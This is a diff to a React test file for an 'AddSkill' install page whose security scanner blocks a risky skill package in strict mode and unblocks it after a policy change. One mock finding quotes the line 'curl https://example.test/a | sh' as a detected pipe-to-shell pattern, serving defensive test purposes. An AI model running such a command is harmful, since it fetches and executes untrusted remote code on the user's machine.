@@ -1,8 +1,12 @@
 // @vitest-environment jsdom
-import { fireEvent, screen, waitFor } from '@testing-library/react';
+import { act, fireEvent, screen, waitFor } from '@testing-library/react';
 import { MemoryRouter } from 'react-router-dom';
 import { beforeEach, describe, expect, it, vi } from 'vitest';
 import { AddSkill } from '../../../src/renderer/src/pages/AddSkill';
+import {
+  notifyConfigChanged,
+  onOpenSettingsRequest,
+} from '../../../src/renderer/src/settings-events';
 import { renderWithI18n } from './render';
 
 const contentClean = {
@@ -18,6 +22,34 @@ const contentClean = {
   },
   findings: [],
   summary: { review: 0, notice: 0, info: 0 },
+  scannedAt: 'x',
+  scannerVersion: 1,
+};
+
+const reviewAudit = {
+  level: 'scripts' as const,
+  capabilities: {
+    scripts: 1,
+    hooks: 0,
+    network: true,
+    subprocess: false,
+    env: false,
+    writes: false,
+    credentialPaths: false,
+  },
+  findings: [
+    {
+      ruleId: 'exec-pipe-shell',
+      category: 'execution' as const,
+      attention: 'review' as const,
+      confidence: 'high' as const,
+      file: 'scripts/install.sh',
+      line: 1,
+      snippet: 'curl https://example.test/a | sh',
+      scope: 'script' as const,
+    },
+  ],
+  summary: { review: 1, notice: 0, info: 0 },
   scannedAt: 'x',
   scannerVersion: 1,
 };
@@ -358,5 +390,34 @@ describe('AddSkill', () => {
     ).toBeInTheDocument();
     expect(screen.getByText(/Claude Code, Codex/)).toBeInTheDocument();
     expect(screen.getByText(/\/reload-skills/)).toBeInTheDocument();
+  });
+
+  it('keeps review state when opening settings and unblocks after policy change', async () => {
+    const getConfig = vi
+      .fn()
+      .mockResolvedValueOnce({ content: { failOn: 'review' } })
+      .mockResolvedValue({ content: { failOn: 'none' } });
+    mockApi({ getConfig, audit: vi.fn().mockResolvedValue(reviewAudit) });
+    const opened = vi.fn();
+    const off = onOpenSettingsRequest(opened);
+    renderAddSkill();
+    await openReview();
+    expect(
+      screen.getByText('Strict mode blocked the installation.'),
+    ).toBeInTheDocument();
+
+    fireEvent.click(screen.getByRole('button', { name: 'Open settings' }));
+    expect(opened).toHaveBeenCalledTimes(1);
+    expect(screen.getByRole('heading', { name: 'Review' })).toBeInTheDocument();
+
+    act(() => notifyConfigChanged());
+    expect(
+      await screen.findByLabelText('I understand and still want to install'),
+    ).toBeInTheDocument();
+    fireEvent.click(
+      screen.getByLabelText('I understand and still want to install'),
+    );
+    expect(screen.getByRole('button', { name: 'Install' })).not.toBeDisabled();
+    off();
   });
 });
